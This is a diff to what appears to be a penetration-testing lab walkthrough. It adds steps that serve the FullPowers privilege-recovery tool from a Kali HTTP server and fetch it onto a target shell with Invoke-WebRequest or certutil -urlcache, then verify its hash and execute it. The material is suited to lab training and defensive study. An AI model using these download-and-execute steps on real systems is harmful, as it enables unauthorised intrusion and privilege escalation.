@@ -1222,26 +1222,48 @@ temporary task uses a service-account logon and a Principal with an explicit
 required-privilege list. This recovers the account's default token; it does not
 change the account to SYSTEM.
 
-PowerShell:
+Fill these blanks before downloading anything:
+
+| Blank | Use this value |
+| --- | --- |
+| `<KALI_IP>` | The VPN address assigned to Kali, usually the IPv4 address on `tun0`. |
+| `<HTTP_PORT>` | One unused Kali TCP port allowed by the current lab, such as `8000`. |
+| `<FULLPOWERS>` | One exact writable destination on the target, such as `C:\Windows\Temp\FullPowers.exe`. |
+
+The helper is not built into Kali or Windows. Download the official v0.1 release
+into a dedicated Kali directory, record its hash, then serve that directory:
+
+```bash
+mkdir -p ~/fullpowers-transfer
+cd ~/fullpowers-transfer
+wget -O FullPowers.exe 'https://github.com/itm4n/FullPowers/releases/download/v0.1/FullPowers.exe'
+sha256sum FullPowers.exe
+python3 -m http.server <HTTP_PORT> --bind <KALI_IP>
+```
+
+Leave the HTTP server running. From a PowerShell target shell, download the
+binary into `<FULLPOWERS>` and print the received hash:
 
 ```powershell
 $tool = '<FULLPOWERS>'
+Invoke-WebRequest -UseBasicParsing -Uri 'http://<KALI_IP>:<HTTP_PORT>/FullPowers.exe' -OutFile $tool
 (Get-FileHash -LiteralPath $tool -Algorithm SHA256).Hash
 & $tool -h
 & $tool
 ```
 
-CMD:
+From a CMD target shell, use the same destination:
 
 ```cmd
+%SystemRoot%\System32\certutil.exe -urlcache -split -f "http://<KALI_IP>:<HTTP_PORT>/FullPowers.exe" "<FULLPOWERS>"
 %SystemRoot%\System32\certutil.exe -hashfile "<FULLPOWERS>" SHA256
 "<FULLPOWERS>" -h
 "<FULLPOWERS>"
 ```
 
-Compare the staged hash with the reviewed source before execution. Use the
-helper's default interactive child first. In that child, verify that the host
-and account stayed the same while the privilege set changed:
+Do not execute the target copy unless its SHA-256 exactly matches the value from
+Kali. Use the helper's default interactive child first. In that child, verify
+that the host and account stayed the same while the privilege set changed:
 
 ```cmd
 %SystemRoot%\System32\hostname.exe
